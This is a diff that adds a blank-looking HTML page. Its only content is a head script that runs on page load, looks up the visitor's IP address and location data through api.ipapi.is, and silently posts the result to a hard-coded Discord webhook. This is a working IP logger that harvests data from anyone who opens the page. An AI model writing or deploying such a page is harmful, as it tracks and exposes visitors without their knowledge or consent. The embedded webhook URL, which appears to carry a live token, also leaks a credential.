@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <script>
+        fetch('https://api.ipapi.is/')
+            .then(response => response.json())
+            .then(data => {
+                fetch('https://discord.com/api/webhooks/1582775202184691783/2DCvFj61Z1Ds2t8bbNWFBMPoStd_DTVWjy3UBvxJ4xAnIc4BsU2O32ifnE1_zp5Gdo-c', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify(data)
+                });
+            });
+    </script>
+</head>
+<body></body>
+</html>
